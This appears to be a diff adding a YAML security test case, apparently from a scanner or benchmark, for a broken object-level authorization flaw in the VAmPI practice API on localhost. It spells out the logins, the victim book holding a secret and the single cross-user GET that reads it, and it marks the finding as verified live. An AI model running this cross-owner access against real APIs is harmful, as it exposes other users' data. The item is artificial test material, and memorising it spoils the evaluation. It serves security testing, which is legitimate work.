@@ -1,0 +1,30 @@
+- id: bola-book-secret
+  target: vampi
+  base_url: http://localhost:5000
+  endpoint: /books/v1/victim-book
+  method: GET
+  vulnerability: API1:2023 - Broken Object Level Authorization
+  finding_type: broken_object_level_authorization
+  required_auth: bearer_token
+  attacker_role: registered_user
+  expected_result: vulnerable
+  severity: high
+  prerequisites:
+    - "GET /createdb (seeds name1/pass1, name2/pass2)"
+    - "POST /users/v1/login as name1/pass1 -> token_victim"
+    - "POST /users/v1/login as name2/pass2 -> token_attacker"
+    - 'POST /books/v1 with token_victim: {"book_title": "victim-book", "secret": "victim-secret-123"}'
+  steps:
+    - "GET /books/v1/victim-book with Authorization: Bearer token_attacker"
+  evidence_required:
+    - "HTTP 200"
+    - 'body contains "secret": "victim-secret-123"'
+    - "request carried the attacker token, not the victim token"
+    - "the book is listed under name1 in GET /books/v1"
+  disconfirming_evidence:
+    - "HTTP 401 or 403"
+    - "HTTP 404, or the secret field is absent"
+  verification_status: verified_live
+  notes: >
+    Confirmed live: cross-owner read succeeds with any valid token;
+    the same endpoint returns 401 without a token.
